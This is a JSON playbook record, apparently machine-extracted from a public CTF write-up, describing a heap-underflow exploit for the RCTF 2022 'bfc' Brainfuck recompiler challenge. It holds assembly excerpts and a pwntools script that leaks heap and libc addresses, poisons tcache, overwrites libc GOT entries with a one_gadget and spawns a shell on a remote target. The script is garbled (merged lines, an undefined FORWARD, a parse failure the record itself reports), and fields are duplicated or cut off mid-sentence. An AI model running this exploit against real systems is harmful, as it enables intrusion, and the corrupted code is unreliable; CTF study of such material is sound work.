@@ -1,0 +1,202 @@
+{
+  "id": "nobodyisnobody-write-ups-eb1e3ee67652",
+  "technique_id": "TECH-CE5C42B1329D0BE4",
+  "name": "bfc",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "heap_exploitation",
+  "platform": "RCTF.2022",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "https"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "here is how the program works: the program allocates an executable zone (of 0x2000 bytes) with mmap, and copy the assembly functions that emulate the brainfuck instructions into it. then it parses all the brainfuck code that we send it, and convert it to x86 call instruction to the corresponding function that emulate it so the produced x86 code looks like a series of call instructions. then at the end of the parsing , the program directly execute the produced x86 code so it's more a recompiler, than an interpreter. So let's have a look to the blackbox that are the assembly functions that emulate each instruction: so, the x86 code is very straight forward. It uses a structure stored in .bss s",
+  "concept": "The vulnerability lies in the bounds checking function, that only check if we pass the upper size limit of chunk (and expand it if it's the case) but it does not check if we pass the lower limit of chunk. so we can say, that we have an heap underflow oob r/w we can read and modify the data that is before our data memory chunk another thing that we will use for exploitation, is the higher bound checking function when we pass the chunk size with the brainfuck ptr, the bound checking function will allocate a chunk of double size, copy old chunk data into it, and free old chunk we will use heavily this mechanism for the exploitation",
+  "objective": "Reproduce the documented solution for bfc and recover the flag.",
+  "prerequisites": [
+    "here is how the program works: the program allocates an executable zone (of 0x2000 bytes) with mmap, and copy the assembly functions that emulate the brainfuck instructions into it. then it parses all the brainfuck code that we send it, and convert it to x86 call instruction to the corresponding function that emulate it so the produced x86 code looks like a series of call instructions. then at the"
+  ],
+  "indicators": [
+    "the setup",
+    "code execution inferno",
+    "code execution inferno (command 2)"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "nobodyisnobody/write-ups",
+    "url": "https://github.com/nobodyisnobody/write-ups/blob/b9cec85168dd73a9e9329b44420024c64f48b8c1/RCTF.2022/pwn/bfc/README.md",
+    "author": "nobodyisnobody",
+    "license": "not stated",
+    "path": "RCTF.2022/pwn/bfc/README.md",
+    "commit": "b9cec85168dd73a9e9329b44420024c64f48b8c1",
+    "retrieved_at": "2026-11-26T14:00:34.807034+00:00",
+    "content_sha256": "3f1efe0aaa70d64e66395604aa7445a083bbce10beac9df42d5816be518a2723",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "76c0c4ce1e6822081ec85362cfabb24147e1497555f297fb21769c4cd2679b97",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 0,
+      "failed": 1,
+      "skipped": 0,
+      "failures": [
+        {
+          "step": 3,
+          "kind": "python",
+          "error": "python: SyntaxError: 'in' expected after for-loop variables (<step-3>, line 89)"
+        }
+      ]
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/nobodyisnobody/write-ups/blob/b9cec85168dd73a9e9329b44420024c64f48b8c1/RCTF.2022/pwn/bfc/README.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/nobodyisnobody/write-ups/blob/b9cec85168dd73a9e9329b44420024c64f48b8c1/RCTF.2022/pwn/bfc/README.md"
+  ],
+  "source_repository": "nobodyisnobody/write-ups",
+  "author": "nobodyisnobody",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 0/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T14:00:34.807105+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "bfc",
+      "heap_exploitation",
+      "RCTF.2022"
+    ],
+    "services": [
+      "https"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "the-setup",
+      "phase": "analysis",
+      "title": "the setup",
+      "action": "here is how the program works: the program allocates an executable zone (of 0x2000 bytes) with mmap, and copy the assembly functions that emulate the brainfuck instructions into it. then it parses all the brainfuck code that we send it, and convert it to x86 call instruction to the corresponding function that emulate it so the produced x86 code looks like a series of call instructions. then at the end of the parsing , the program directly execute the produced x86 code so it's more a recompiler,\n\nDocumented artifact:\n; structure pointed by rdi\n; offsets:\n;    0x0  --> data memory chunk address\n;    0x8  --> data memory chunk size\n;    0x10 --> actual brainfuck ptr value\n;    0x18 --> --x mapped memory chunk containing instructions functions\n;    0x20 --> pointer to malloc() function\n;    0x28 --> pointer to free() function\n;    0x30 --> pointer to memcpy() function\n;\n; this function check higher bound of data memory chunk, (but not lower bound)\ncheckbounds:\n\tmov    rax,QWORD PTR [rdi+0x8]\t; data mem size\n\tmov    rbx,QWORD PTR [rdi+0x10]  ; actual ptr value\n\tinc    rbx\n\tcmp    rax,rbx\t\t\t\t\t; check if ptr if eventually bigger then chunk size if incremented\n\tjg     next\n\tpush   rdi\n\tmov    rax,QWORD PTR [rdi+0x20]\t; malloc function\n\tmov    rdi,QWORD PTR [rdi+0x8]\t; chunk size\n\tshl    rdi,1\t\t\t\t\t; double the chunk size\n\tcall   rax\t\t\t\t\t\t; call malloc\n\tmov    rdi,QWORD PTR [rsp]\n\tpush   rax\t\t\t\t\t\t; save new chunk addr on stack\n\tmov    rdx,QWORD PTR [rdi+0x8]\t\t; chunk old size\n\tmov    r",
+      "purpose": "",
+      "precondition": "here is how the program works: the program allocates an executable zone (of 0x2000 bytes) with mmap, and copy the assembly functions that emulate the brainfuck instructions into it. then it parses all the brainfuck code that we send it, and convert it to x86 call instruction to the corresponding function that emulate it so the produced x86 code looks like a series of call instructions. then at the",
+      "command": "",
+      "code": "",
+      "language": "assembly",
+      "tool": "",
+      "expected": "",
+      "next_step": "code execution inferno",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "code-execution-inferno",
+      "phase": "analysis",
+      "title": "code execution inferno",
+      "action": "that plan seems to have emerge from a wicked mind 🙃 .. anyway.. it works..😅 but I lost a lot of time with the code execution at the end of the exploitation when I had the allocation in libc getting code execution with libc-2.35 is not so easy than in older versions most of the classic hooks have been removed, many function pointers are mangled the program ends with _exit() so not exit handlers tricks possible.. so...while disassembling libc_message function , the function that spit out a message\n\nDocumented artifact:\n=> 0x00007fcba8fb8f67 :\tmov    rsi,QWORD PTR [rbp-0x108]\n   0x00007fcba8fb8f6e :\tmov    rdx,r14\n   0x00007fcba8fb8f71 :\tadd    r15,0x4\n   0x00007fcba8fb8f75 :\tcall   0x7fcba8f853e0  (it's _memcpy, at GOT+0x40",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "assembly",
+      "tool": "",
+      "expected": "0xebcf8 execve(\"/bin/sh\", rsi, rdx)\nconstraints:\n  address rbp-0x78 is writable\n  [rsi] == NULL || rsi == NULL\n  [rdx] == NULL || rdx == NULL",
+      "next_step": "",
+      "fallback": "when malloc or free failed for example, I saw that it calls two functions via libc GOT, and as libc GOT is half RELRO, it is writable, and not mangled of course if you look at libc_message source code in glibc, in sysdeps/posix/libc_fatal.",
+      "risk": "low"
+    },
+    {
+      "id": "code-execution-inferno-command-2",
+      "phase": "analysis",
+      "title": "code execution inferno (command 2)",
+      "action": "that plan seems to have emerge from a wicked mind 🙃 .. anyway.. it works..😅 but I lost a lot of time with the code execution at the end of the exploitation when I had the allocation in libc getting code execution with libc-2.35 is not so easy than in older versions most of the classic hooks have been removed, many function pointers are mangled the program ends with _exit() so not exit handlers tricks possible.. so...while disassembling libc_message function , the function that spit out a message",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python\n# -*- coding: utf-8 -*-\nfrom pwn import *\n\ncontext.update(arch=\"amd64\", os=\"linux\")\ncontext.log_level = 'info'\n\nexe = ELF(\"bfc\")\nlibc = ELF(\"./libc.so.6\")\t\t# libc 2.35 from ubuntu 22.04\n\n# change -l0 to -l1 for more gadgets\ndef one_gadget(filename, base_addr=0):\n  return [(int(i)+base_addr) for i in subprocess.check_output(['one_gadget', '--raw', '-l1', filename]).decode().split(' ')]\n\n# shortcuts\ndef logbase(): log.info(\"libc base = %#x\" % libc.address)\ndef logleak(name, val):  log.info(name+\" = %#x\" % val)\ndef sa(delim,data): return p.sendafter(delim,data)\ndef sla(delim,line): return p.sendlineafter(delim,line)\ndef sl(line): return p.sendline(line)\ndef rcu(d1, d2=0):\n  p.recvuntil(d1, drop=True)\n  # return data between d1 and d2\n  if (d2):\n    return p.recvuntil(d2,drop=True)\n\nhost, port = \"{target_ip}\", \"3301\"\n\nif args.REMOTE:\n  p = remote(host,port)\nelse:\n  p = process([exe.path])\n\n# move backward pointer until we send a zero, restore back content to not overwrite data (8 bytes each time)\ndef goback(back):\n  back = back>>3\n  old = p.recv(1)\n  p.send('A')\n  while (back>0):\n    p.send(old)\n    old = p.recv(1)\n    if (back==1):\n      p.send(b'\\x00')\n    else:\n      p.send('A')\n    back -=1\n\n# advance pointer until we send a zero, restore back content to not overwrite data (8 bytes each time)\ndef goforward(amount):\n  amount = amount>>3\n  old = p.recv(1)\n  p.send('A')\n  while (amount>0):\n    p.send(old)\n    old = p.recv(1)\n    if (amount==1):\n      p.send(b'\\x00')\n    else:\n      p.send('A')\n    amount -=1\n\n# BACK function\nBACK = '>>>>>>>.,[,>>>>>>>>.,]'\n\npayload = '>'*0x10\t\t# advance to allocate a bigger chunk\npayload += '.>.>.>.>.>.>.>'\t# leak heap pointer\npayload += FORWARD\t\t# advance ptr to allocate a 0x90 size chunk\npayload += BACK\t\t\t# move ptr back until we reach tcache_perthread_struct->counts for 0x90 chunk size\npayload += '>'\t# set tcache chunk 0x90 size entry to 7\n\npayload += FORWARD\t\t# advance ptr to allocate a 0x100 (0x110 real) sized chunk, it will fre 0x90 chunk (make it goes to unsorted)\npayload += BACK\t\t\t# move ptr back until we reach unsorted libc address of 0x90 freed chunk\npayload += '.>'*8\t\t# leak unsorted libcaddress\npayload += BACK\t\t\t# move ptr back until we reach tcache_perthread_struct->counts for 0x200 (0x210 real) chunk size\npayload += '>'\t\t# increase tcache_perthread_struct->counts for 0x210 size to 1 \npayload += FORWARD\t\t# move ptr forward to next chunk address for chunk size of 0x210 chunks\npayload += ',>,>,>,>,>,>,>,>'\t# write target address of libc got to next chunk address for chunk size of 0x210 chunks, our target\npayload += FORWARD\t\t# advance ptr until it allocate a 0x200 (0x210 real) size chunk\npayload += BACK\t\t\t# go back to beginning of our new chunk in libc got\npayload += ',>,>,>,>,>,>,>,>'*12\t# overwrite 12 entries of libc cGOT\npayload += '>'*0x1c0\t# launch last malloc(0x400) that will give us code exec\n\nsla('size of code:', str(len(payload)))\nsla('code:', payload)\n\n# get our leak\nleak = u64(p.recv(8))\nprint('leak = '+hex(leak))\nheap = (leakcounts for 0x90 chunk size, and set the counts to 7\ngoforward(0x13738)\t\t# move forward until it allocate a 0x100 (0x110 real) tcache chunk,  0x90 chunk will be freed, and will go to unsorted (as counts==7)\ngoback(0x128)\t\t\t# move back ptr to reach unsorted address in 0x90 freed chunk\n\n# get our libc leak\nlibc.address = u64(p.recv(8))-0x219c00\t\t# calculate libc base\nlogbase()\n\nonegadgets = one_gadget(libc.path, libc.address)\n\ngoback(0x13670)\t\t\t# move back ptr to reach tcache_perthread_struct->counts for 0x210 (0x210 real) chunk size, and set the counts to 1\ngoforward(0x130)\t\t# move ptr forward to next chunk address for chunk size of 0x210 chunks\np.send(p64(libc.address+0x219040))\t# write target GOT address as next 0x210 chunk address, our target\n\ngoforward(0x13700)\t\t# move forward until it allocate a 0x200 (0x210 real) tcache chunk,  it will be allocated in libc GOT\ngoback(0x140)\t\t\t# move backward to reach beginning of our new chunk in libc GOT\n\n# gadget to clear rsi,rdx and jump to strlen() via libc got\ntarget = libc.address+0x5bf67\nlogleak('target', target)\n# overwrite 12 GOT entries, 10 first with our one gadget\n# 2 last with our gadget in libc that clears rsi and rdx, and jump to strlen (libc.GOT+0x40)\np.send(p64(onegadgets[10])*10+p64(target)*2)\n\n# now we got shell !!!\np.sendline('id;echo \"bingo!!!\"')\n\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "0xebcf8 execve(\"/bin/sh\", rsi, rdx)\nconstraints:\n  address rbp-0x78 is writable\n  [rsi] == NULL || rsi == NULL\n  [rdx] == NULL || rdx == NULL",
+      "next_step": "",
+      "fallback": "when malloc or free failed for example, I saw that it calls two functions via libc GOT, and as libc GOT is half RELRO, it is writable, and not mangled of course if you look at libc_message source code in glibc, in sysdeps/posix/libc_fatal.",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "the-setup",
+      "phase": "analysis",
+      "title": "the setup",
+      "action": "here is how the program works: the program allocates an executable zone (of 0x2000 bytes) with mmap, and copy the assembly functions that emulate the brainfuck instructions into it. then it parses all the brainfuck code that we send it, and convert it to x86 call instruction to the corresponding function that emulate it so the produced x86 code looks like a series of call instructions. then at the end of the parsing , the program directly execute the produced x86 code so it's more a recompiler,\n\nDocumented artifact:\n; structure pointed by rdi\n; offsets:\n;    0x0  --> data memory chunk address\n;    0x8  --> data memory chunk size\n;    0x10 --> actual brainfuck ptr value\n;    0x18 --> --x mapped memory chunk containing instructions functions\n;    0x20 --> pointer to malloc() function\n;    0x28 --> pointer to free() function\n;    0x30 --> pointer to memcpy() function\n;\n; this function check higher bound of data memory chunk, (but not lower bound)\ncheckbounds:\n\tmov    rax,QWORD PTR [rdi+0x8]\t; data mem size\n\tmov    rbx,QWORD PTR [rdi+0x10]  ; actual ptr value\n\tinc    rbx\n\tcmp    rax,rbx\t\t\t\t\t; check if ptr if eventually bigger then chunk size if incremented\n\tjg     next\n\tpush   rdi\n\tmov    rax,QWORD PTR [rdi+0x20]\t; malloc function\n\tmov    rdi,QWORD PTR [rdi+0x8]\t; chunk size\n\tshl    rdi,1\t\t\t\t\t; double the chunk size\n\tcall   rax\t\t\t\t\t\t; call malloc\n\tmov    rdi,QWORD PTR [rsp]\n\tpush   rax\t\t\t\t\t\t; save new chunk addr on stack\n\tmov    rdx,QWORD PTR [rdi+0x8]\t\t; chunk old size\n\tmov    r",
+      "purpose": "",
+      "precondition": "here is how the program works: the program allocates an executable zone (of 0x2000 bytes) with mmap, and copy the assembly functions that emulate the brainfuck instructions into it. then it parses all the brainfuck code that we send it, and convert it to x86 call instruction to the corresponding function that emulate it so the produced x86 code looks like a series of call instructions. then at the",
+      "command": "",
+      "code": "",
+      "language": "assembly",
+      "tool": "",
+      "expected": "",
+      "next_step": "code execution inferno",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "code-execution-inferno",
+      "phase": "analysis",
+      "title": "code execution inferno",
+      "action": "that plan seems to have emerge from a wicked mind 🙃 .. anyway.. it works..😅 but I lost a lot of time with the code execution at the end of the exploitation when I had the allocation in libc getting code execution with libc-2.35 is not so easy than in older versions most of the classic hooks have been removed, many function pointers are mangled the program ends with _exit() so not exit handlers tricks possible.. so...while disassembling libc_message function , the function that spit out a message\n\nDocumented artifact:\n=> 0x00007fcba8fb8f67 :\tmov    rsi,QWORD PTR [rbp-0x108]\n   0x00007fcba8fb8f6e :\tmov    rdx,r14\n   0x00007fcba8fb8f71 :\tadd    r15,0x4\n   0x00007fcba8fb8f75 :\tcall   0x7fcba8f853e0  (it's _memcpy, at GOT+0x40",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "assembly",
+      "tool": "",
+      "expected": "0xebcf8 execve(\"/bin/sh\", rsi, rdx)\nconstraints:\n  address rbp-0x78 is writable\n  [rsi] == NULL || rsi == NULL\n  [rdx] == NULL || rdx == NULL",
+      "next_step": "",
+      "fallback": "when malloc or free failed for example, I saw that it calls two functions via libc GOT, and as libc GOT is half RELRO, it is writable, and not mangled of course if you look at libc_message source code in glibc, in sysdeps/posix/libc_fatal.",
+      "risk": "low"
+    },
+    {
+      "id": "code-execution-inferno-command-2",
+      "phase": "analysis",
+      "title": "code execution inferno (command 2)",
+      "action": "that plan seems to have emerge from a wicked mind 🙃 .. anyway.. it works..😅 but I lost a lot of time with the code execution at the end of the exploitation when I had the allocation in libc getting code execution with libc-2.35 is not so easy than in older versions most of the classic hooks have been removed, many function pointers are mangled the program ends with _exit() so not exit handlers tricks possible.. so...while disassembling libc_message function , the function that spit out a message",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python\n# -*- coding: utf-8 -*-\nfrom pwn import *\n\ncontext.update(arch=\"amd64\", os=\"linux\")\ncontext.log_level = 'info'\n\nexe = ELF(\"bfc\")\nlibc = ELF(\"./libc.so.6\")\t\t# libc 2.35 from ubuntu 22.04\n\n# change -l0 to -l1 for more gadgets\ndef one_gadget(filename, base_addr=0):\n  return [(int(i)+base_addr) for i in subprocess.check_output(['one_gadget', '--raw', '-l1', filename]).decode().split(' ')]\n\n# shortcuts\ndef logbase(): log.info(\"libc base = %#x\" % libc.address)\ndef logleak(name, val):  log.info(name+\" = %#x\" % val)\ndef sa(delim,data): return p.sendafter(delim,data)\ndef sla(delim,line): return p.sendlineafter(delim,line)\ndef sl(line): return p.sendline(line)\ndef rcu(d1, d2=0):\n  p.recvuntil(d1, drop=True)\n  # return data between d1 and d2\n  if (d2):\n    return p.recvuntil(d2,drop=True)\n\nhost, port = \"{target_ip}\", \"3301\"\n\nif args.REMOTE:\n  p = remote(host,port)\nelse:\n  p = process([exe.path])\n\n# move backward pointer until we send a zero, restore back content to not overwrite data (8 bytes each time)\ndef goback(back):\n  back = back>>3\n  old = p.recv(1)\n  p.send('A')\n  while (back>0):\n    p.send(old)\n    old = p.recv(1)\n    if (back==1):\n      p.send(b'\\x00')\n    else:\n      p.send('A')\n    back -=1\n\n# advance pointer until we send a zero, restore back content to not overwrite data (8 bytes each time)\ndef goforward(amount):\n  amount = amount>>3\n  old = p.recv(1)\n  p.send('A')\n  while (amount>0):\n    p.send(old)\n    old = p.recv(1)\n    if (amount==1):\n      p.send(b'\\x00')\n    else:\n      p.send('A')\n    amount -=1\n\n# BACK function\nBACK = '>>>>>>>.,[,>>>>>>>>.,]'\n\npayload = '>'*0x10\t\t# advance to allocate a bigger chunk\npayload += '.>.>.>.>.>.>.>'\t# leak heap pointer\npayload += FORWARD\t\t# advance ptr to allocate a 0x90 size chunk\npayload += BACK\t\t\t# move ptr back until we reach tcache_perthread_struct->counts for 0x90 chunk size\npayload += '>'\t# set tcache chunk 0x90 size entry to 7\n\npayload += FORWARD\t\t# advance ptr to allocate a 0x100 (0x110 real) sized chunk, it will fre 0x90 chunk (make it goes to unsorted)\npayload += BACK\t\t\t# move ptr back until we reach unsorted libc address of 0x90 freed chunk\npayload += '.>'*8\t\t# leak unsorted libcaddress\npayload += BACK\t\t\t# move ptr back until we reach tcache_perthread_struct->counts for 0x200 (0x210 real) chunk size\npayload += '>'\t\t# increase tcache_perthread_struct->counts for 0x210 size to 1 \npayload += FORWARD\t\t# move ptr forward to next chunk address for chunk size of 0x210 chunks\npayload += ',>,>,>,>,>,>,>,>'\t# write target address of libc got to next chunk address for chunk size of 0x210 chunks, our target\npayload += FORWARD\t\t# advance ptr until it allocate a 0x200 (0x210 real) size chunk\npayload += BACK\t\t\t# go back to beginning of our new chunk in libc got\npayload += ',>,>,>,>,>,>,>,>'*12\t# overwrite 12 entries of libc cGOT\npayload += '>'*0x1c0\t# launch last malloc(0x400) that will give us code exec\n\nsla('size of code:', str(len(payload)))\nsla('code:', payload)\n\n# get our leak\nleak = u64(p.recv(8))\nprint('leak = '+hex(leak))\nheap = (leakcounts for 0x90 chunk size, and set the counts to 7\ngoforward(0x13738)\t\t# move forward until it allocate a 0x100 (0x110 real) tcache chunk,  0x90 chunk will be freed, and will go to unsorted (as counts==7)\ngoback(0x128)\t\t\t# move back ptr to reach unsorted address in 0x90 freed chunk\n\n# get our libc leak\nlibc.address = u64(p.recv(8))-0x219c00\t\t# calculate libc base\nlogbase()\n\nonegadgets = one_gadget(libc.path, libc.address)\n\ngoback(0x13670)\t\t\t# move back ptr to reach tcache_perthread_struct->counts for 0x210 (0x210 real) chunk size, and set the counts to 1\ngoforward(0x130)\t\t# move ptr forward to next chunk address for chunk size of 0x210 chunks\np.send(p64(libc.address+0x219040))\t# write target GOT address as next 0x210 chunk address, our target\n\ngoforward(0x13700)\t\t# move forward until it allocate a 0x200 (0x210 real) tcache chunk,  it will be allocated in libc GOT\ngoback(0x140)\t\t\t# move backward to reach beginning of our new chunk in libc GOT\n\n# gadget to clear rsi,rdx and jump to strlen() via libc got\ntarget = libc.address+0x5bf67\nlogleak('target', target)\n# overwrite 12 GOT entries, 10 first with our one gadget\n# 2 last with our gadget in libc that clears rsi and rdx, and jump to strlen (libc.GOT+0x40)\np.send(p64(onegadgets[10])*10+p64(target)*2)\n\n# now we got shell !!!\np.sendline('id;echo \"bingo!!!\"')\n\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "0xebcf8 execve(\"/bin/sh\", rsi, rdx)\nconstraints:\n  address rbp-0x78 is writable\n  [rsi] == NULL || rsi == NULL\n  [rdx] == NULL || rdx == NULL",
+      "next_step": "",
+      "fallback": "when malloc or free failed for example, I saw that it calls two functions via libc GOT, and as libc GOT is half RELRO, it is writable, and not mangled of course if you look at libc_message source code in glibc, in sysdeps/posix/libc_fatal.",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T14:00:35.245356+00:00",
+  "updated_at": "2026-11-26T14:00:35.245372+00:00"
+}
